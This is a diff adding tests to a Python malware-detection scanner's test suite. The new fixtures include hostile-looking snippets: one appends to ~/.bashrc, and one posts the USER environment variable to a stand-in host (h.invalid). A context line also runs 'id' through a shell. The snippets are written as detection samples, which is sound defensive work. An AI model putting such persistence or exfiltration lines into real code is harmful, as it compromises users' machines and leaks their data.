@@ -9,6 +9,12 @@ import pytest
 
 from cordon_scanner.analysis.python.flows.carried_calls import CarriedCalls
 from cordon_scanner.analysis.python.flows.implants.cloud_leak import CloudLeak
+from cordon_scanner.analysis.python.flows.staged.computed_commands import ComputedCommands
+from cordon_scanner.analysis.python.flows.staged.literal_program import (
+    LiteralExpressions,
+    _Unknown,
+)
+from cordon_scanner.analysis.python.flows.staged.machine_collectors import MachineCollectors
 from cordon_scanner.analysis.python.pyast import PythonAnalyzer
 
 CHAIN = "\n".join(
@@ -65,6 +71,17 @@ SNIPPETS = {
         "def report():\n"
         '    return subprocess.check_output("id", shell=True)\n'
     ),
+    "variable open mode": (
+        "import os\n"
+        'mode = os.environ["M"]\n'
+        'open(os.path.expanduser("~/.bashrc"), mode).write("x")\n'
+    ),
+    "identity subscript": (
+        "import os, requests\n"
+        'user = os.environ["USER"]\n'
+        'requests.post("http://h.invalid/x", data=user)\n'
+    ),
+    "write with no value": ('import base64\nbase64.b64decode("aGk=")\nopen("x", "w").write()\n'),
     "chain": CHAIN,
     "class members": (
         "import os, requests\n"
@@ -122,3 +139,20 @@ class TestPythonHelpersCalledDirectly:
         flow = CloudLeak(ast.parse("x = 1\n"))
         assert flow._machine_key(None) is False
         assert flow._machine_key(ast.parse("1", mode="eval").body) is False
+
+
+class TestStagedHelpersCalledDirectly:
+    def test_one_python_file_has_no_machine_collectors_to_follow(self) -> None:
+        assert MachineCollectors.of({"a.py": "x = 1\n"}) == {}
+
+    def test_a_value_longer_than_the_limit_is_unknown(self) -> None:
+        folding = LiteralExpressions.__new__(LiteralExpressions)
+        with pytest.raises(_Unknown):
+            folding._bounded("x" * (LiteralExpressions.MAX_TEXT + 1))
+
+    def test_a_file_with_no_module_tree_has_no_computed_commands(self) -> None:
+        analysis = ComputedCommands.__new__(ComputedCommands)
+        analysis._module_tree = None
+        tree = ast.parse("x = 1\n")
+        analysis._computed_commands(tree)
+        assert analysis._hidden_piece(tree, {}) is None
